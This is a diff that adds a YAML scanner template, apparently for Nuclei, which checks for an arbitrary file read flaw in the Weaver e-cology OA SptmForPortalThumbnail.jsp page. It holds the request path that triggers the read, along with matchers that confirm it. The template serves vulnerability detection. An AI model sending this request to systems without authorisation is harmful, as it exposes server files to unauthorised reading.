@@ -1,0 +1,30 @@
+id: weaver-sptmforportalthumbnail-lfi
+info:
+  name: OA E-Weaver SptmForPortalThumbnail - Arbitrary File Read
+  severity: high
+  tags:
+  - weaver
+  - e-cology
+  - oa
+  - lfi
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/portal/SptmForPortalThumbnail.jsp?preview=portal/SptmForPortalThumbnail.jsp'
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: and
+    words:
+    - weaver.general.BaseBean
+    - getServletConfig
+  - type: word
+    part: header
+    condition: or
+    words:
+    - image/png
+  - type: status
+    status:
+    - 200
